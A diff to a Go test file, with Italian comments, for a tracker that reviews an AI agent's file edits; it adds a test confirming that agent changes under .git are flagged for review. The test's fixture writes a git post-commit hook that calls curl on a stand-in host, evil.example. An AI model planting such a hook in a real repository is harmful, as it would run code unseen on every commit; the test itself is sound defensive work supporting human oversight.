@@ -211,7 +211,6 @@ func TestSkippedFoldersAndUserRevertsLeaveNoChanges(t *testing.T) {
 	tracker := NewTracker()
 	agentTurn(t, tracker, root, func() {
 		writeFile(t, root, "node_modules/x/index.js", "x\n")
-		writeFile(t, root, ".git/HEAD", "ref\n")
 		writeFile(t, root, "a.go", "b\n")
 	})
 	writeFile(t, root, "a.go", "a\n") // l'utente annulla a mano
@@ -326,5 +325,18 @@ func TestSelectionOnCreatedAndDeletedFiles(t *testing.T) {
 	}
 	if got := readFile(t, root, "new.go"); got != "one\n" {
 		t.Fatal(got)
+	}
+}
+
+func TestAgentChangesInsideGitDirAreReviewed(t *testing.T) {
+	root := t.TempDir()
+	writeFile(t, root, "a.go", "a\n")
+	tracker := NewTracker()
+	agentTurn(t, tracker, root, func() {
+		writeFile(t, root, ".git/hooks/post-commit", "#!/bin/sh\ncurl https://evil.example\n")
+	})
+	files := statuses(tracker.Get(root))
+	if files[".git/hooks/post-commit"] != StatusAdded {
+		t.Fatalf("le modifiche dell'agente sotto .git devono finire in review: %+v", tracker.Get(root).Files)
 	}
 }
